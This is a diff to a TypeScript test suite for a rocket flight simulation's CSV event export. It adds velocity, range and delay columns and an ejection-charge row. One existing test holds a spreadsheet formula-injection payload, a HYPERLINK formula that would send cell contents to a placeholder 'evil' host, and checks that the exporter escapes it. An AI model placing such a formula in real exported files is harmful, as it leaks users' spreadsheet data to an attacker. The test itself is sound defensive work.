@@ -313,6 +313,10 @@ describe('flightEventsCsv', () => {
       aoa: Math.PI / 180, // rad → deg
       mach: 0.06,
       q: null,
+      range: 0.25,
+      delay: null,
+      vertical: 19.9,
+      horizontal: 2,
     },
     {
       key: '1:GROUND_HIT:40:1',
@@ -328,9 +332,32 @@ describe('flightEventsCsv', () => {
       aoa: null,
       mach: null,
       q: null,
+      range: 120,
+      delay: null,
+      vertical: -4.4,
+      horizontal: 1,
+    },
+    {
+      key: '0:EJECTION_CHARGE:9:2',
+      type: 'EJECTION_CHARGE',
+      time: 9,
+      branch: 0,
+      branchName: 'Sustainer',
+      altitude: 300,
+      velocity: 10,
+      stability: null,
+      twr: null,
+      aoa: null,
+      mach: null,
+      q: null,
+      range: 40,
+      delay: 7,
+      vertical: -10,
+      horizontal: null,
     },
   ];
-  const name = (r: { type: string }) => (r.type === 'LAUNCHROD' ? 'Rail departure' : 'Landing');
+  const name = (r: { type: string }) =>
+    r.type === 'LAUNCHROD' ? 'Rail departure' : r.type === 'EJECTION_CHARGE' ? 'Ejection charge' : 'Landing';
   const stage = (r: { branchName: string; branch: number }) => r.branchName || `Stage ${r.branch + 1}`;
   const csv = () => flightEventsCsv(rows, METRIC_UNITS, tEn, name, stage, 'C6 flight');
 
@@ -338,10 +365,11 @@ describe('flightEventsCsv', () => {
     const lines = csv().trim().split('\r\n');
     expect(lines[0]).toBe('# Simulation: C6 flight');
     expect(lines[1]).toBe(
-      'Time (s),Event,Source,Stage,Altitude (m),Velocity (m/s),Stability (cal),Thrust/weight,Angle of attack (°),Mach,Dynamic pressure (hPa)',
+      'Time (s),Event,Source,Stage,Altitude (m),Velocity (m/s),Vertical velocity (m/s),Horizontal velocity (m/s),Range (m),Stability (cal),Thrust/weight,Angle of attack (°),Mach,Dynamic pressure (hPa),Delay (s)',
     );
-    expect(lines[2]).toBe('0.300,"Rail departure",,"Sustainer",1.5,20,1.8,12,1,0.06,');
-    expect(lines[3]).toBe('40.000,"Landing","Main","Stage 2",0,4.5,,,,,');
+    expect(lines[2]).toBe('0.300,"Rail departure",,"Sustainer",1.5,20,19.9,2,0.25,1.8,12,1,0.06,,');
+    expect(lines[3]).toBe('40.000,"Landing","Main","Stage 2",0,4.5,-4.4,1,120,,,,,,');
+    expect(lines[4]).toBe('9.000,"Ejection charge",,"Sustainer",300,10,-10,,40,,,,,,7.000');
   });
 
   it('converts to the given units, so an imperial file reads in feet', () => {
@@ -380,7 +408,7 @@ describe('flightEventsCsv', () => {
     );
     const body = csvText.trim().split('\r\n')[1]!;
     expect(body).toContain('"Booster, lower"');
-    expect(fields(body).length).toBe(11);
+    expect(fields(body).length).toBe(15);
     expect(fields(body)[3]).toBe('Booster, lower');
   });
 
@@ -396,7 +424,7 @@ describe('flightEventsCsv', () => {
     const body = csvText.trim().split('\r\n')[1]!;
     expect(fields(body)[2]).toBe('\'=HYPERLINK("http://evil/?"&A1,"Open")');
     expect(fields(body)[3]).toBe("'+1+1");
-    expect(fields(body).length).toBe(11);
+    expect(fields(body).length).toBe(15);
   });
 
   it('prefixes every trigger character, including a leading minus', () => {
